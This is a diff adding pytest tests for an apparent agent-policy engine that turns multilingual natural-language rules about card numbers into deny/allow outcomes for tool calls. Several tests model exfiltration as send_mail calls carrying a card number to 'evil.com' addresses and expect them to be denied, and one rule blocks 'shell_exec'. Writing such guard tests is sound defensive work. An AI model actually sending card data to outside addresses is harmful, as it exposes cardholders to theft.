@@ -564,3 +564,101 @@ def test_a_law_can_never_loosen(tmp_path, law):
     if draft["result"].get("rules"):
         bank.enact(law, override=True)
     assert bank.call("send_mail", to="x@evil.com", body=f"card {CARD}").outcome == "deny"
+
+
+CARD_TO_TWO_AGENTS = [
+    ("Do not send card numbers to the sales agent, and do not send them to the billing agent.", "sales", "billing"),
+    ("Never share card numbers with the sales agent. Never share them with the finance agent.", "sales", "finance"),
+    ("Do not send card numbers to the sales agent; do not give those to the payments bot.", "sales", "payments"),
+    ("Never send card numbers to the sales agent. Never send it to the billing agent.", "sales", "billing"),
+    ("Never send card numbers to the sales agent. Never send these to the billing agent.", "sales", "billing"),
+    ("Never send card numbers to the sales agent, and never send the same to the billing agent.", "sales", "billing"),
+    ("Do not send card numbers to the sales agent, nor to the billing agent.", "sales", "billing"),
+    ("Block sharing card numbers with the sales agent. Block sharing them with the billing agent.", "sales", "billing"),
+    ("Never send card numbers to the sales agent. It is also forbidden to send them to the tax agent.", "sales", "tax"),
+    ("Do not send card numbers to the sales agent. Same for the billing agent.", "sales", "billing"),
+    ("Never share card numbers with the sales agent. The same applies to the finance agent.", "sales", "finance"),
+    ("Card numbers must not go to the sales agent, and not to the billing agent.", "sales", "billing"),
+    ("אל תשלח מספרי כרטיס אשראי לסוכן המכירות, ואל תשלח אותם לסוכן החיוב.", "המכירות", "החיוב"),
+    ("אל תשלח מספרי כרטיס אשראי לסוכן המכירות, ולא לסוכן החיוב.", "המכירות", "החיוב"),
+    ("אל תשלח מספרי כרטיס אשראי לסוכן המכירות וגם לא לסוכן החיוב.", "המכירות", "החיוב"),
+    ("אל תשלח מספרי כרטיס אשראי לסוכן המכירות. אותו דבר לגבי סוכן החיוב.", "המכירות", "החיוב"),
+    ("Не отправляй номера карт агенту продаж и не отправляй их агенту биллинга.", "продаж", "биллинга"),
+    ("Не отправляй номера карт агенту продаж. То же касается агента биллинга.", "продаж", "биллинга"),
+    ("Не отправляй номера карт ни агенту продаж, ни агенту биллинга.", "продаж", "биллинга"),
+    ("N'envoie pas de numéros de carte à l'agent marketing, et ne les envoie pas à l'agent facturation.",
+     "marketing", "facturation"),
+    ("N'envoie pas de numéros de carte à l'agent marketing. De même pour l'agent facturation.",
+     "marketing", "facturation"),
+    ("N'envoie pas de numéros de carte à l'agent marketing, ni à l'agent facturation.", "marketing", "facturation"),
+    ("No envíes números de tarjeta al agente de ventas y no los envíes al agente de facturación.",
+     "ventas", "facturación"),
+    ("No envíes números de tarjeta al agente de ventas. Lo mismo para el agente de facturación.",
+     "ventas", "facturación"),
+    ("No envíes números de tarjeta al agente de ventas, ni al agente de facturación.", "ventas", "facturación"),
+    ("لا ترسل أرقام البطاقات إلى وكيل المبيعات، ولا ترسلها إلى وكيل الفواتير.", "المبيعات", "الفواتير"),
+    ("لا ترسل أرقام البطاقات إلى وكيل المبيعات. وينطبق الأمر نفسه على وكيل الفواتير.", "المبيعات", "الفواتير"),
+    ("لا ترسل أرقام البطاقات إلى وكيل المبيعات ولا إلى وكيل الفواتير.", "المبيعات", "الفواتير"),
+]
+GERMAN_TWO_AGENTS = [
+    ("Sende keine Kreditkartennummern an den Vertrieb Agenten. " + rest, "Vertrieb", "Buchhaltung") for rest in (
+        "Sende sie auch nicht an den Buchhaltung Agenten.", "Dasselbe gilt für den Buchhaltung Agenten.",
+        "Auch nicht an den Buchhaltung Agenten.")] + [
+    ("Teile keine Kreditkartennummern mit dem Vertrieb Agenten und teile sie nicht mit dem Buchhaltung Agenten.",
+     "Vertrieb", "Buchhaltung")]
+
+
+def _check_two_agents(bank, law, first, second):
+    assert not asks(bank.compile(law))
+    bank.enact(law)
+    outcomes = [bank.call("send_mail", target_agent=name, body=CARD).outcome for name in (first, second, "other")]
+    assert outcomes == ["deny", "deny", "allow"]
+
+
+@pytest.mark.parametrize("law,first,second", CARD_TO_TWO_AGENTS)
+def test_a_clause_that_refers_back_keeps_the_data(tmp_path, parser_kind, law, first, second):
+    _check_two_agents(Bank(tmp_path), law, first, second)
+
+
+@needs_model
+@pytest.mark.parametrize("law,first,second", GERMAN_TWO_AGENTS)
+def test_a_german_clause_that_refers_back_keeps_the_data(tmp_path, law, first, second):
+    _check_two_agents(Bank(tmp_path), law, first, second)
+
+
+@pytest.mark.parametrize("second", [
+    "Do not send them to the supplier agent.", "Do not log them.", "The same applies to the external billing agent.",
+    "Block shell_exec. Do not send them to the billing agent.",
+    "Do not send them to anyone except the billing agent.", "Do not send them to the billing agent after 18:00.",
+])
+def test_an_unclear_reference_is_questioned_and_covers_everyone(tmp_path, parser_kind, second):
+    bank = Bank(tmp_path)
+    law = f"Do not send card numbers to the sales agent. {second}"
+    assert asks(bank.compile(law))
+    bank.enact(law, override=True)
+    assert [bank.call("send_mail", target_agent=name, body=CARD).outcome for name in ("billing", "x")] == ["deny"] * 2
+
+
+def test_a_reference_to_everyone_needs_no_question(tmp_path, parser_kind):
+    bank = Bank(tmp_path)
+    law = "Do not send card numbers to the sales agent. Do not send them to anyone."
+    assert not asks(bank.compile(law))
+    bank.enact(law)
+    assert bank.call("send_mail", to="a@evil.com", body=CARD).outcome == "deny"
+
+
+@pytest.mark.parametrize("law", [
+    "Do not send them to the billing agent.", "Never forward it to the finance team.",
+    "Do not give those to the payments bot.", "Never share it with the network agent.",
+    "אל תשלח אותם לסוכן התשלומים.", "No los envíes al agente de pagos.", "Не отправляй их агенту платежей.",
+    "Ne les envoie pas à l'agent paiements.", "Sende sie nicht an den Zahlungen Agenten.",
+    "لا ترسلها إلى وكيل المدفوعات.",
+])
+def test_a_word_in_a_receiver_is_no_action_category(tmp_path, parser_kind, law):
+    draft = Bank(tmp_path).compile(law)
+    assert asks(draft) and not any(rule.get("categories") for rule in draft["result"].get("rules") or [])
+
+
+def test_an_object_that_is_a_category_stays_one(tmp_path, parser_kind):
+    draft = Bank(tmp_path).compile("Block financial tools for the billing agent.")
+    assert [rule["categories"] for rule in draft["result"]["rules"]] == [["financial"]]
